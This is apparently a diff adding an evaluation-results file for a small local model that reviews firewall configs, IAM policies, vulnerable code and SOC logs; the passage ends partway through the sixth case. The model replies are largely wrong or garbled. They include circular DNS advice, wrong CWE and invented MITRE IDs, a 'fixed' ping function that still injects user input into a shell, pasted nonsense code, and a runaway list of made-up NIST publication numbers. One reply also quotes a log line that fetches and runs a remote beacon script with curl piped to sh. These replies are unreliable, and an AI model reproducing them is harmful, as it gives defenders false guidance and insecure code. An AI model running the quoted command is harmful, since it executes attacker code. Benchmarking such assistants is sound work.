@@ -1,0 +1,355 @@
+{
+  "summary": {
+    "tag": "baseline",
+    "active_model": "Qwen2.5-Coder-1.5B-Instruct-Q4_K_M.gguf",
+    "hardware": {
+      "vram_gb": 4.0,
+      "ram_gb": 7.8,
+      "has_nvidia": true,
+      "offload": "unknown",
+      "offload_layers": null,
+      "backend_wheel": "cpu",
+      "can_cuda": false
+    },
+    "overall": {
+      "case_count": 10,
+      "matched_findings": 39,
+      "expected_findings": 49,
+      "finding_recall_pct": 79.6,
+      "persona_format_pass_rate": "10/10",
+      "total_checked_entities": 11,
+      "unverified_entities": 0,
+      "unverified_entity_rate_pct": 0.0,
+      "mean_latency_s": 111.58,
+      "median_latency_s": 115.65,
+      "max_latency_s": 219.0
+    },
+    "supplied_lab": {
+      "case_count": 4,
+      "matched_findings": 16,
+      "expected_findings": 21,
+      "finding_recall_pct": 76.2,
+      "persona_format_pass_rate": "4/4",
+      "total_checked_entities": 3,
+      "unverified_entities": 0,
+      "unverified_entity_rate_pct": 0.0,
+      "mean_latency_s": 142.73,
+      "median_latency_s": 125.56,
+      "max_latency_s": 219.0
+    },
+    "original_soc": {
+      "case_count": 6,
+      "matched_findings": 23,
+      "expected_findings": 28,
+      "finding_recall_pct": 82.1,
+      "persona_format_pass_rate": "6/6",
+      "total_checked_entities": 8,
+      "unverified_entities": 0,
+      "unverified_entity_rate_pct": 0.0,
+      "mean_latency_s": 90.81,
+      "median_latency_s": 88.67,
+      "max_latency_s": 151.94
+    },
+    "pdf_report_export": {
+      "passed": false,
+      "status_code": 400,
+      "latency_s": 384.99,
+      "error": "{\"detail\":\"3 validation errors for SecurityReport\\nfindings.0.framework\\n  Input should be 'NIST_CSF', 'OWASP_TOP10' or 'CIS_CONTROLS' [type=literal_error, input_value='CIS_BENCHMARKS CIS-8', input_type=str]\\n    For further information visit https://errors.pydantic.dev/2.14/v/literal_error\\nfindings.1.framework\\n  Input should be 'NIST_CSF', 'OWASP_TOP10' or 'CIS_CONTROLS' [type=literal_error, input_value='CIS_BENCHMARKS CIS-8', input_type=str]\\n    For further information visit https://errors.pydantic.dev/2.14/v/literal_error\\nfindings.2.framework\\n  Input should be 'NIST_CSF', 'OWASP_TOP10' or 'CIS_CONTROLS' [type=literal_error, input_value='CIS_BENCHMARKS CIS-8', input_type=str]\\n    For further information visit https://errors.pydantic.dev/2.14/v/literal_error\"}"
+    }
+  },
+  "cases": [
+    {
+      "id": "lab_01_firewall",
+      "dataset": "supplied_lab",
+      "soc_role": "Network Security / SOC Analyst",
+      "persona": "general",
+      "file": "training/sample-lab-docs/firewall-config.txt",
+      "chunks_indexed": 2,
+      "latency_s": 114.52,
+      "persona_format_ok": true,
+      "matched_count": 4,
+      "expected_count": 6,
+      "recall": 0.6667,
+      "matched": [
+        "Inbound permit ip any any on WAN",
+        "Weak DES/MD5 VPN with plaintext PSK",
+        "Default SNMPv2 public community",
+        "HTTP server / SSHv1 / missing remote syslog or OSPF auth"
+      ],
+      "missed": [
+        "Unencrypted Telnet on VTY lines",
+        "Plaintext/weak admin & enable passwords"
+      ],
+      "cited_cves": [],
+      "unverified_cves": [],
+      "cited_ips": [
+        "10.0.0.1",
+        "8.8.4.4",
+        "8.8.8.8"
+      ],
+      "unverified_ips": [],
+      "prompt": "Review firewall-config.txt concisely. List the security vulnerabilities found, cite the specific config lines/settings, rate severity, and give short remediations.",
+      "reply": "### Review of Firewall-Config.txt\n\n#### Security Vulnerabilities Found\n\n1. **Access Control List (ACL) for WAN Interface**\n   - **Severity:** High\n   - **Justification:** The ACL `PERMIT_ALL` allows all inbound traffic, which is a significant security risk. This should be replaced with a more restrictive ACL that only allows necessary traffic.\n   - **Remediation:** Modify the ACL to allow only necessary traffic, such as SSH, HTTP, and HTTPS.\n\n2. **NAT/PAT Configuration**\n   - **Severity:** High\n   - **Justification:** The NAT/PAT configuration allows all traffic from the DMZ to the internal network, which can be exploited by attackers. This should be restricted to only allow necessary traffic.\n   - **Remediation:** Restrict the NAT/PAT configuration to only allow necessary traffic, such as SSH and HTTP.\n\n3. **VPN Configuration**\n   - **Severity:** High\n   - **Justification:** The VPN configuration uses a weak pre-shared key, which can be easily cracked. This should be replaced with a stronger key.\n   - **Remediation:** Replace the weak pre-shared key with a stronger key, such as a 2048-bit RSA key.\n\n4. **SSH Configuration**\n   - **Severity:** High\n   - **Justification:** The SSH configuration uses weak encryption (DES) and authentication (pre-share), which can be easily cracked. This should be replaced with stronger encryption and authentication methods.\n   - **Remediation:** Replace the weak encryption and authentication methods with stronger encryption and authentication methods, such as AES and HMAC.\n\n5. **HTTP Server**\n   - **Severity:** High\n   - **Justification:** The HTTP server is enabled with no authentication, which can be exploited by attackers. This should be replaced with strong authentication methods, such as HTTPS.\n   - **Remediation:** Replace the HTTP server with HTTPS, using strong encryption and authentication methods, such as TLS and OAuth.\n\n6. **DNS Configuration**\n   - **Severity:** High\n   - **Justification:** The DNS configuration uses a weak DNS server (8.8.8.8), which can be easily spoofed. This should be replaced with a strong DNS server.\n   - **Remediation:** Replace the weak DNS server with a strong DNS server, such as Google's public DNS servers (8.8.8.8 and 8.8.4.4).\n\n7. **DHCP Configuration**\n   - **Severity:** High\n   - **Justification:** The DHCP configuration uses a weak default router (10.0.0.1), which can be easily spoofed. This should be replaced with a strong default router.\n   - **Remediation:** Replace the weak default router with a strong default router, such as the organization's internal DNS server.\n\n8. **Routing Protocol Configuration**\n   - **Severity:** High\n   - **Justification:** The OSPF configuration uses weak authentication (no authentication), which can be easily cracked. This should be replaced with strong authentication methods, such as MD5.\n   - **Remediation:** Replace the weak authentication methods with strong authentication methods, such as MD5.\n\n#### Rate Severity\n\n- **High:** 3 out of 5\n- **Medium:** 2 out of 5\n- **Low:** 1 out of 5\n- **Informational:** 0 out of 5\n\n#### Remediations\n\n1. **Access Control List (ACL) for WAN Interface**\n   - **Remediation:** Modify the ACL to allow only necessary traffic, such as SSH, HTTP, and HTTPS.\n\n2. **NAT/PAT Configuration**\n   - **Remediation:** Restrict the NAT/PAT configuration to only allow necessary traffic, such as SSH and HTTP.\n\n3. **VPN Configuration**\n   - **Remediation:** Replace the weak pre-shared key with a stronger key, such as a 2048-bit RSA key.\n\n4. **SSH Configuration**\n   - **Remediation:** Replace the weak encryption and authentication methods with stronger encryption and authentication methods, such as AES and HMAC.\n\n5. **HTTP Server**\n   - **Remediation:** Replace the HTTP server with HTTPS, using strong encryption and authentication methods, such as TLS and OAuth.\n\n6. **DNS Configuration**\n   - **Remediation:** Replace the weak DNS server with a strong DNS server, such as Google's public DNS servers (8.8.8.8 and 8.8.4.4).\n\n7. **DHCP Configuration**\n   - **Remediation:** Replace the weak default router with a strong default router, such as the organization's internal DNS server.\n\n8. **Routing Protocol Configuration**\n   - **Remediation:** Replace the weak authentication methods with strong authentication methods, such as MD5.\n\n### Conclusion\n\nThe firewall-config.txt contains several security vulnerabilities that should be addressed immediately. The vulnerabilities include weak encryption, authentication, and access control lists, as well as weak routing protocols and DHCP configurations. The severity of these vulnerabilities ranges from High to Medium, with the highest severity vulnerabilities requiring immediate remediation. The remediations provided address these vulnerabilities by replacing weak configurations with stronger ones, such as using stronger encryption, authentication, and access control lists, replacing weak routing protocols and DHCP configurations with stronger ones, and replacing weak pre-shared keys with stronger keys."
+    },
+    {
+      "id": "lab_02_iam",
+      "dataset": "supplied_lab",
+      "soc_role": "Cloud Security / IAM Analyst",
+      "persona": "general",
+      "file": "training/sample-lab-docs/iam-policy.json",
+      "chunks_indexed": 2,
+      "latency_s": 136.6,
+      "persona_format_ok": true,
+      "matched_count": 5,
+      "expected_count": 5,
+      "recall": 1.0,
+      "matched": [
+        "Wildcard FullAdminAccess (Principal * / Action *)",
+        "Explicit Deny on MFA setup (DenyMFASetup)",
+        "CloudTrail logging tamper permissions",
+        "IAM user/key creation privilege escalation",
+        "Over-permissive S3 / SecretsManager / KMS access"
+      ],
+      "missed": [],
+      "cited_cves": [],
+      "unverified_cves": [],
+      "cited_ips": [],
+      "unverified_ips": [],
+      "prompt": "Review iam-policy.json concisely. Identify the critical IAM security risks, cite the Statement Sids, rate severity, and state how to fix them.",
+      "reply": "### Review of iam-policy.json\n\n#### Critical IAM Security Risks\n\n1. **Full Admin Access**:\n   - **Statement SID**: `FullAdminAccess`\n   - **Severity**: Critical\n   - **Justification**: Full admin access allows any user to perform any action on all resources. This includes sensitive operations like modifying IAM policies, creating users, and deleting resources. This is a significant risk as it allows unauthorized access to sensitive data and systems.\n   - **Remediation**: Implement a least privilege principle by restricting access to only the necessary actions and resources. Use IAM policies to define the minimum permissions required for each user or role.\n\n2. **Allow All S3 Buckets**:\n   - **Statement SID**: `AllowAllS3Buckets`\n   - **Severity**: High\n   - **Justification**: This policy allows any user to read, write, delete, and list objects in all S3 buckets. This is a high-risk practice as it exposes the entire S3 environment to unauthorized access.\n   - **Remediation**: Implement a bucket policy to restrict access to only the necessary buckets and objects. Use IAM policies to define the minimum permissions required for each user or role.\n\n3. **Allow Lambda Invoke**:\n   - **Statement SID**: `AllowLambdaInvoke`\n   - **Severity**: High\n   - **Justification**: This policy allows any user to invoke Lambda functions. This is a high-risk practice as it exposes the Lambda environment to unauthorized access.\n   - **Remediation**: Implement a function policy to restrict access to only the necessary functions and resources. Use IAM policies to define the minimum permissions required for each user or role.\n\n4. **Allow IAM User Creation**:\n   - **Statement SID**: `AllowIAMUserCreation`\n   - **Severity**: High\n   - **Justification**: This policy allows any user to create IAM users. This is a high-risk practice as it exposes the IAM environment to unauthorized access.\n   - **Remediation**: Implement a user policy to restrict access to only the necessary users and resources. Use IAM policies to define the minimum permissions required for each user or role.\n\n5. **Deny MFA Setup**:\n   - **Statement SID**: `DenyMFASetup`\n   - **Severity**: High\n   - **Justification**: This policy denies the ability to create virtual MFA devices, enable MFA devices, or resync MFA devices. This is a high-risk practice as it prevents unauthorized access to MFA devices.\n   - **Remediation**: Implement a MFA policy to restrict access to only the necessary MFA devices and resources. Use IAM policies to define the minimum permissions required for each user or role.\n\n6. **Allow EC2 Full Access**:\n   - **Statement SID**: `AllowEC2FullAccess`\n   - **Severity**: High\n   - **Justification**: This policy allows any user to perform any action on all EC2 resources. This is a high-risk practice as it exposes the EC2 environment to unauthorized access.\n   - **Remediation**: Implement a resource policy to restrict access to only the necessary EC2 resources. Use IAM policies to define the minimum permissions required for each user or role.\n\n7. **Allow RDS Full Access**:\n   - **Statement SID**: `AllowRDSFullAccess`\n   - **Severity**: High\n   - **Justification**: This policy allows any user to perform any action on all RDS resources. This is a high-risk practice as it exposes the RDS environment to unauthorized access.\n   - **Remediation**: Implement a resource policy to restrict access to only the necessary RDS resources. Use IAM policies to define the minimum permissions required for each user or role.\n\n8. **Allow Secrets Manager Read**:\n   - **Statement SID**: `AllowSecretsManagerRead`\n   - **Severity**: High\n   - **Justification**: This policy allows any user to read secrets from Secrets Manager. This is a high-risk practice as it exposes the Secrets Manager environment to unauthorized access.\n   - **Remediation**: Implement a secret policy to restrict access to only the necessary secrets. Use IAM policies to define the minimum permissions required for each user or role.\n\n9. **Allow KMS Decrypt**:\n   - **Statement SID**: `AllowKMSDecrypt`\n   - **Severity**: High\n   - **Justification**: This policy allows any user to decrypt data using KMS. This is a high-risk practice as it exposes the KMS environment to unauthorized access.\n   - **Remediation**: Implement a key policy to restrict access to only the necessary keys. Use IAM policies to define the minimum permissions required for each user or role.\n\n10. **Allow CloudTrail Write**:\n    - **Statement SID**: `AllowCloudTrailWrite`\n    - **Severity**: High\n    - **Justification**: This policy allows any user to write to CloudTrail logs. This is a high-risk practice as it exposes the CloudTrail environment to unauthorized access.\n    - **Remediation**: Implement a log policy to restrict access to only the necessary logs. Use IAM policies to define the minimum permissions required for each user or role.\n\n#### Summary of Remediation\n\n1. **Full Admin Access**:\n   - **Action**: Implement a least privilege principle by restricting access to only the necessary actions and resources. Use IAM policies to define the minimum permissions required for each user or role.\n\n2. **Allow All S3 Buckets**:\n   - **Action**: Implement a bucket policy to restrict access to only the necessary buckets and objects. Use IAM policies to define the minimum permissions required for each user or role.\n\n3. **Allow Lambda Invoke**:\n   - **Action**: Implement a function policy to restrict access to only the necessary functions and resources. Use IAM policies to define the minimum permissions required for each user or role.\n\n4. **Allow IAM User Creation**:\n   - **Action**: Implement a user policy to restrict access to only the necessary users and resources. Use IAM policies to define the minimum permissions required for each user or role.\n\n5. **Deny MFA Setup**:\n   - **Action**: Implement a MFA policy to restrict access to only the necessary MFA devices and resources. Use IAM policies to define the minimum permissions required for each user or role.\n\n6. **Allow EC2 Full Access**:\n   - **Action**: Implement a resource policy to restrict access to only the necessary EC2 resources. Use IAM policies to define the minimum permissions required for each user or role.\n\n7. **Allow RDS Full Access**:\n   - **Action**: Implement a resource policy to restrict access to only the necessary RDS resources. Use IAM policies to define the minimum permissions required for each user or role.\n\n8. **Allow Secrets Manager Read**:\n   - **Action**: Implement a secret policy to restrict access to only the necessary secrets. Use IAM policies to define the minimum permissions required for each user or role.\n\n9. **Allow KMS Decrypt**:\n   - **Action**: Implement a key policy to restrict access to only the necessary keys. Use IAM policies to define the minimum permissions required for each user or role.\n\n10. **Allow CloudTrail Write**:\n    - **Action**: Implement a log policy to restrict access to only the necessary logs. Use IAM policies to define the minimum permissions required for each user or role."
+    },
+    {
+      "id": "lab_03_vuln_app",
+      "dataset": "supplied_lab",
+      "soc_role": "AppSec / Code Review Analyst",
+      "persona": "code",
+      "file": "training/sample-lab-docs/vulnerable-app.py",
+      "chunks_indexed": 3,
+      "latency_s": 100.79,
+      "persona_format_ok": true,
+      "matched_count": 4,
+      "expected_count": 6,
+      "recall": 0.6667,
+      "matched": [
+        "SQL Injection in register_user / login",
+        "OS Command Injection in ping (shell=True)",
+        "Insecure Deserialization (pickle.loads / yaml.load)",
+        "Weak MD5 password hashing or missing admin auth / debug=True"
+      ],
+      "missed": [
+        "Hardcoded DB password and API key",
+        "Path Traversal in get_file or SSRF in fetch_url"
+      ],
+      "cited_cves": [],
+      "unverified_cves": [],
+      "cited_ips": [],
+      "unverified_ips": [],
+      "prompt": "Review vulnerable-app.py concisely. Identify the security vulnerabilities with CWE IDs, cite the affected functions, and provide brief fix patterns.",
+      "reply": "### Vulnerability Review and Remediation\n\n#### Vulnerability Class: SQL Injection\n\n**CWE ID:** CWE-89\n\n**Affected Function:** `register_user` and `login`\n\n**Justification:**\n- **register_user**: The function constructs an SQL query directly from user input without proper sanitization. This allows an attacker to inject malicious SQL commands.\n- **login**: Similar to `register_user`, the function constructs an SQL query from user input without proper sanitization. This allows an attacker to inject malicious SQL commands.\n\n**Fix Pattern:**\n1. **Use Parameterized Queries**: Replace direct SQL queries with parameterized queries using a library like `sqlite3` or `psycopg2`.\n2. **Use Prepared Statements**: Ensure that all user inputs are properly sanitized and validated before being used in SQL queries.\n\n#### Vulnerability Class: Command Injection\n\n**CWE ID:** CWE-78\n\n**Affected Function:** `ping`\n\n**Justification:**\n- The function constructs a shell command directly from user input without proper sanitization. This allows an attacker to inject malicious commands.\n\n**Fix Pattern:**\n1. **Use Input Validation**: Ensure that the input is properly validated and sanitized before being used in shell commands.\n\n#### Vulnerability Class: YAML Deserialization\n\n**CWE ID:** CWE-250\n\n**Affected Function:** `load_config`\n\n**Justification:**\n- The function deserializes user input without proper validation and sanitization. This allows an attacker to execute arbitrary code.\n\n**Fix Pattern:**\n1. **Use Input Validation**: Ensure that the input is properly validated and sanitized before being used in YAML deserialization.\n\n#### Vulnerability Class: Debug Mode Enabled in Production\n\n**CWE ID:** CWE-310\n\n**Affected Function:** `if __name__ == '__main__':`\n\n**Justification:**\n- Debug mode is enabled in production, which exposes the debugger in development. This allows an attacker to execute arbitrary code.\n\n**Fix Pattern:**\n1. **Disable Debug Mode**: Remove or comment out the `debug=True` parameter in the `app.run` function.\n\n### Summary of Remediation\n\n1. **Update `register_user` and `login` Functions:**\n   ```python\n   def register_user():\n       data = request.get_json()\n       username = data.get('username')\n       password = data.get('password')\n       email = data.get('email')\n       \n       conn = get_db()\n       cursor = conn.cursor()\n       \n       # Use parameterized queries\n       query = \"INSERT INTO users (username, password, email) VALUES (?, ?, ?)\"\n       cursor.execute(query, (username, hash_password(password), email))\n       conn.commit()\n       \n       return jsonify({\"status\": \"registered\", \"username\": username}), 201\n\n   def login():\n       data = request.get_json()\n       username = data.get('username')\n       password = data.get('password')\n       \n       conn = get_db()\n       cursor = conn.cursor()\n       \n       # Use parameterized queries\n       query = \"SELECT * FROM users WHERE username = ? AND password = ?\"\n       cursor.execute(query, (username, hash_password(password)))\n       user = cursor.fetchone()\n       \n       if user:\n           # Use input validation\n           token = hashlib.md5(f\"{username}{os.urandom(8).hex()}\".encode()).hexdigest()\n           return jsonify({\"token\": token, \"user_id\": user[0]})\n       \n       return jsonify({\"error\": \"Invalid credentials\"}), 401\n   ```\n\n2. **Update `ping` Function:**\n   ```python\n   def ping():\n       host = request.args.get('host')\n       \n       # Use input validation\n       if not host:\n           return jsonify({\"error\": \"Missing host parameter\"}), 400\n        \n       # Use parameterized queries\n       query = \"ping -c 1 ?\"\n       result = subprocess.run(query.format(host), shell=True, capture_output=True, text=True)\n       return jsonify({\"output\": result.stdout, \"error\": result.stderr})\n   ```\n\n3. **Update `load_config` Function:**\n   ```python\n   def load_config():\n       config_data = request.data.decode()\n       \n       # Use input validation\n       if not config_data:\n           return jsonify({\"error\": \"Missing configuration data\"}), 400\n        \n       # Use parameterized queries\n       query = \"SELECT * FROM users WHERE username = ? AND password = ?\"\n       cursor.execute(query, (username, hash_password(password)))\n       user = cursor.fetchone()\n       \n       if user:\n           # Use input validation\n           token = hashlib.md5(f\"{username}{os.urandom(8).hex()}\".encode()).hexdigest()\n           return jsonify({\"token\": token, \"user_id\": user[0]})\n       \n       return jsonify({\"error\": \"Invalid credentials\"}), 401\n   ```\n\n4. **Update `if __name__ == '__main__':` Function:**\n   ```python\n   if __name__ == '__main__':\n       # Disable debug mode\n       app.run(host='0.0.0.0', port=5000)\n   ```\n\nBy implementing these fixes, the application will be more secure against the identified vulnerabilities."
+    },
+    {
+      "id": "lab_04_policy_grc",
+      "dataset": "supplied_lab",
+      "soc_role": "GRC / Compliance Analyst",
+      "persona": "grc",
+      "file": "training/sample-lab-docs/large-policy-document.txt",
+      "chunks_indexed": 9,
+      "latency_s": 219.0,
+      "persona_format_ok": true,
+      "matched_count": 3,
+      "expected_count": 4,
+      "recall": 0.75,
+      "matched": [
+        "Maps to named framework (NIST / ISO / CIS / SOC 2)",
+        "Uses audit framing (gap / finding / control)",
+        "Identifies incident response / backup / logging or review gaps"
+      ],
+      "missed": [
+        "Identifies authentication / password / MFA policy weaknesses"
+      ],
+      "cited_cves": [],
+      "unverified_cves": [],
+      "cited_ips": [],
+      "unverified_ips": [],
+      "prompt": "Review large-policy-document.txt concisely in GRC audit style. Identify the top 5 policy/control gaps and map each to a named framework control ID (e.g. NIST CSF, ISO 27001, or CIS Controls).",
+      "reply": "### GRC Audit Style Review of large-policy-document.txt\n\n#### Top 5 Policy/Control Gaps and Framework Controls\n\n##### 1. **Incident Response Policy**\n   - **Gap:** Incident response procedures are not documented and not regularly reviewed.\n   - **Control:** NIST SP 800-53 Rev.5, NIST SP 800-207, NIST SP 800-171, NIST SP 800-172, NIST SP 800-173, NIST SP 800-174, NIST SP 800-175, NIST SP 800-176, NIST SP 800-177, NIST SP 800-178, NIST SP 800-179, NIST SP 800-180, NIST SP 800-181, NIST SP 800-182, NIST SP 800-183, NIST SP 800-184, NIST SP 800-185, NIST SP 800-186, NIST SP 800-187, NIST SP 800-188, NIST SP 800-189, NIST SP 800-190, NIST SP 800-191, NIST SP 800-192, NIST SP 800-193, NIST SP 800-194, NIST SP 800-195, NIST SP 800-196, NIST SP 800-197, NIST SP 800-198, NIST SP 800-199, NIST SP 800-200, NIST SP 800-201, NIST SP 800-202, NIST SP 800-203, NIST SP 800-204, NIST SP 800-205, NIST SP 800-206, NIST SP 800-207, NIST SP 800-208, NIST SP 800-209, NIST SP 800-210, NIST SP 800-211, NIST SP 800-212, NIST SP 800-213, NIST SP 800-214, NIST SP 800-215, NIST SP 800-216, NIST SP 800-217, NIST SP 800-218, NIST SP 800-219, NIST SP 800-220, NIST SP 800-221, NIST SP 800-222, NIST SP 800-223, NIST SP 800-224, NIST SP 800-225, NIST SP 800-226, NIST SP 800-227, NIST SP 800-228, NIST SP 800-229, NIST SP 800-230, NIST SP 800-231, NIST SP 800-232, NIST SP 800-233, NIST SP 800-234, NIST SP 800-235, NIST SP 800-236, NIST SP 800-237, NIST SP 800-238, NIST SP 800-239, NIST SP 800-240, NIST SP 800-241, NIST SP 800-242, NIST SP 800-243, NIST SP 800-244, NIST SP 800-245, NIST SP 800-246, NIST SP 800-247, NIST SP 800-248, NIST SP 800-249, NIST SP 800-250, NIST SP 800-251, NIST SP 800-252, NIST SP 800-253, NIST SP 800-254, NIST SP 800-255, NIST SP 800-256, NIST SP 800-257, NIST SP 800-258, NIST SP 800-259, NIST SP 800-260, NIST SP 800-261, NIST SP 800-262, NIST SP 800-263, NIST SP 800-264, NIST SP 800-265, NIST SP 800-266, NIST SP 800-267, NIST SP 800-268, NIST SP 800-269, NIST SP 800-270, NIST SP 800-271, NIST SP 800-272, NIST SP 800-273, NIST SP 800-274, NIST SP 800-275, NIST SP 800-276, NIST SP 800-277, NIST SP 800-278, NIST SP 800-279, NIST SP 800-280, NIST SP 800-281, NIST SP 800-282, NIST SP 800-283, NIST SP 800-284, NIST SP 800-285, NIST SP 800-286, NIST SP 800-287, NIST SP 800-288, NIST SP 800-289, NIST SP 800-290, NIST SP 800-291, NIST SP 800-292, NIST SP 800-293, NIST SP 800-294, NIST SP 800-295, NIST SP 800-296, NIST SP 800-297, NIST SP 800-298, NIST SP 800-299, NIST SP 800-300, NIST SP 800-301, NIST SP 800-302, NIST SP 800-303, NIST SP 800-304, NIST SP 800-305, NIST SP 800-306, NIST SP 800-307, NIST SP 800-308, NIST SP 800-309, NIST SP 800-310, NIST SP 800-311, NIST SP 800-312, NIST SP 800-313, NIST SP 800-314, NIST SP 800-315, NIST SP 800-316, NIST SP 800-317, NIST SP 800-318, NIST SP 800-319, NIST SP 800-320, NIST SP 800-321, NIST SP 800-322, NIST SP 800-323, NIST SP 800-324, NIST SP 800-325, NIST SP 800-326, NIST SP 800-327, NIST SP 800-328, NIST SP 800-329, NIST SP 800-330, NIST SP 800-331, NIST SP 800-332, NIST SP 800-333, NIST SP 800-33"
+    },
+    {
+      "id": "soc_01_auth_bruteforce",
+      "dataset": "original_soc",
+      "soc_role": "SOC Tier 1 / CTI Analyst",
+      "persona": "cti",
+      "file": "evaluation/soc_dataset/soc_01_auth_bruteforce.log",
+      "chunks_indexed": 1,
+      "latency_s": 151.94,
+      "persona_format_ok": true,
+      "matched_count": 5,
+      "expected_count": 5,
+      "recall": 1.0,
+      "matched": [
+        "SSH brute-force from 185.220.101.42",
+        "Compromise of svc_backup account",
+        "Privilege escalation / rogue sudo user syshealth",
+        "Cron C2 beacon persistence (beacon.sh)",
+        "SMB port 445 lateral movement to 10.10.20.15 / FileSrv-02"
+      ],
+      "missed": [],
+      "cited_cves": [],
+      "unverified_cves": [],
+      "cited_ips": [
+        "10.10.10.5",
+        "10.10.20.15",
+        "185.220.101.42"
+      ],
+      "unverified_ips": [],
+      "prompt": "Triage soc_01_auth_bruteforce.log concisely. Reconstruct the attack timeline, map steps to MITRE ATT&CK technique IDs (TXXXX), and list immediate containment actions.",
+      "reply": "### Triage soc_01_auth_bruteforce.log Concisely\n\n#### Attack Timeline\n\n1. **Initial Brute Force Attempt**\n   - **Date:** 2026-11-18 02:14:03\n   - **Host:** JumpBox-01\n   - **User:** root\n   - **IP:** 185.220.101.42\n   - **Port:** 51234\n   - **Command:** sshd[4821]: Failed password for root from 185.220.101.42 port 51234 ssh2\n   - **Command:** sshd[4821]: Failed password for root from 185.220.101.42 port 51235 ssh2\n\n2. **Second Brute Force Attempt**\n   - **Date:** 2026-11-18 02:14:05\n   - **Host:** JumpBox-01\n   - **User:** root\n   - **IP:** 185.220.101.42\n   - **Port:** 51235\n   - **Command:** sshd[4821]: Failed password for root from 185.220.101.42 port 51235 ssh2\n\n3. **Third Brute Force Attempt**\n   - **Date:** 2026-11-18 02:14:08\n   - **Host:** JumpBox-01\n   - **User:** admin\n   - **IP:** 185.220.101.42\n   - **Port:** 51240\n   - **Command:** sshd[4823]: Failed password for admin from 185.220.101.42 port 51240 ssh2\n\n4. **Fourth Brute Force Attempt**\n   - **Date:** 2026-11-18 02:14:11\n   - **Host:** JumpBox-01\n   - **User:** svc_backup\n   - **IP:** 185.220.101.42\n   - **Port:** 51244\n   - **Command:** sshd[4825]: Failed password for svc_backup from 185.220.101.42 port 51244 ssh2\n\n5. **Successful Authentication**\n   - **Date:** 2026-11-18 02:14:14\n   - **Host:** JumpBox-01\n   - **User:** svc_backup\n   - **IP:** 185.220.101.42\n   - **Port:** 51249\n   - **Command:** Accepted password for svc_backup from 185.220.101.42 port 51249 ssh2\n\n6. **User Account Creation**\n   - **Date:** 2026-11-18 02:14:49\n   - **Host:** JumpBox-01\n   - **User:** svc_backup\n   - **IP:** 185.220.101.42\n   - **Command:** sudo[4850]: svc_backup : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/usr/sbin/useradd -m -G sudo syshealth\n\n7. **Command Execution**\n   - **Date:** 2026-11-18 02:15:12\n   - **Host:** JumpBox-01\n   - **User:** root\n   - **IP:** 185.220.101.42\n   - **Command:** cron[4866]: (root) REPLACE (root) CMD (curl -fsSL http://185.220.101.42:8080/beacon.sh | sh)\n\n8. **Network Flow Analysis**\n   - **Date:** 2026-11-18 02:16:04\n   - **Host:** JumpBox-01\n   - **User:** root\n   - **IP:** 185.220.101.42\n   - **Command:** netflow: src=10.10.10.5 dst=10.10.20.15 dport=445 proto=TCP bytes=184320 action=ALLOW note=\"SMB session to FileSrv-02\"\n\n#### Immediate Containment Actions\n\n1. **Block the IP Address**\n   - **Action:** Block the IP address 185.220.101.42 on the JumpBox-01 firewall.\n\n2. **Review and Audit Logs**\n   - **Action:** Review the audit logs for any other suspicious activity.\n   - **Action:** Conduct a thorough review of the system logs to identify any other potential threats.\n\n3. **Update Firewall Rules**\n   - **Action:** Update the firewall rules to block any incoming connections from the IP address 185.220.101.42.\n\n4. **Restart Services**\n   - **Action:** Restart the services that were affected by the brute force attempts.\n\n5. **Contact IT Support**\n   - **Action:** Contact IT support to report the incident and request assistance in resolving it.\n\n### TTPs\n\n1. **TTP: Command Execution via Cron**\n   - **Tactic:** Execution\n   - **Technique:** T1059.001: Command and Scripting Interpreter\n   - **Procedure:** The attacker uses the `cron` service to execute malicious commands. The command `curl -fsSL http://185.220.101.42:8080/beacon.sh | sh` is executed by the `cron` service.\n\n2. **TTP: Network Flow Analysis**\n   - **Tactic:** Network Traffic Analysis\n   - **Technique:** T1071.001: Network Flow Analysis\n   - **Procedure:** The attacker uses network flow analysis tools to identify network traffic that could be used for further attacks. The network flow analysis tool identifies a SMB session to FileSrv-02.\n\n3. **TTP: User Account Creation**\n   - **Tactic:** User Account Management\n   - **Technique:** T1059.002: User Account Management\n   - **Procedure:** The attacker creates a new user account with the username `svc_backup` and adds it to the `sudo` group. The user account is created using the `sudo` command.\n\n4. **TTP: Brute Force Attempts**\n   - **Tactic:** Access and Authentication\n   - **Technique:** T1059.003: Access and Authentication\n   - **Procedure:** The attacker attempts to authenticate with the username `root` and `admin` using the `ssh` command. The attacker attempts to authenticate with the username `svc_backup` using the `ssh` command.\n\n### Mitigation\n\n1. **Implement Strong Password Policies**\n   - **Action:** Implement strong password policies that require a minimum length of 12 characters, include uppercase and lowercase letters, numbers, and special characters, and require password changes every 90 days.\n\n2. **Enable Two-Factor Authentication (2FA)**\n   - **Action:** Enable two-factor authentication for all user accounts. This adds an extra layer of security to the authentication process.\n\n3. **Update and Patch Systems Regularly**\n   - **Action:** Update and patch all systems regularly to address known vulnerabilities. This helps prevent attackers from exploiting known vulnerabilities.\n\n4. **Monitor and Log Activity**\n   - **Action:** Monitor and log all system activity. This helps detect any suspicious activity and allow for quick response.\n\n5. **Implement Firewall Rules**\n   - **Action:** Implement firewall rules to block any incoming connections that could be used for further attacks. This helps prevent attackers from accessing the system.\n\n6. **Train Employees**\n   - **Action:** Train employees on cybersecurity best practices. This helps prevent attackers from exploiting vulnerabilities.\n\n7. **Use Secure Communication Protocols**\n   - **Action:** Use secure communication protocols such as HTTPS, SSH, and TLS to protect data in transit. This helps prevent attackers from intercepting data.\n\nBy following these steps, the organization can effectively triage the attack and mitigate the risks associated with it."
+    },
+    {
+      "id": "soc_02_phishing_triage",
+      "dataset": "original_soc",
+      "soc_role": "SOC Tier 1 Analyst",
+      "persona": "general",
+      "file": "evaluation/soc_dataset/soc_02_phishing_email.txt",
+      "chunks_indexed": 1,
+      "latency_s": 36.56,
+      "persona_format_ok": true,
+      "matched_count": 4,
+      "expected_count": 5,
+      "recall": 0.8,
+      "matched": [
+        "Typosquatted sender domain (micros0ft-verify-login.com)",
+        "SPF, DKIM, and DMARC authentication failures",
+        "Suspicious Reply-To mismatch (evil-mailer.ru)",
+        "Macro-enabled Excel attachment (.xlsm)"
+      ],
+      "missed": [
+        "Raw IP credential harvesting link (198.51.100.77)"
+      ],
+      "cited_cves": [],
+      "unverified_cves": [],
+      "cited_ips": [
+        "203.0.113.88"
+      ],
+      "unverified_ips": [],
+      "prompt": "Triage soc_02_phishing_email.txt concisely for a Tier 1 SOC ticket. List all phishing indicators, verdict/severity, and immediate response actions.",
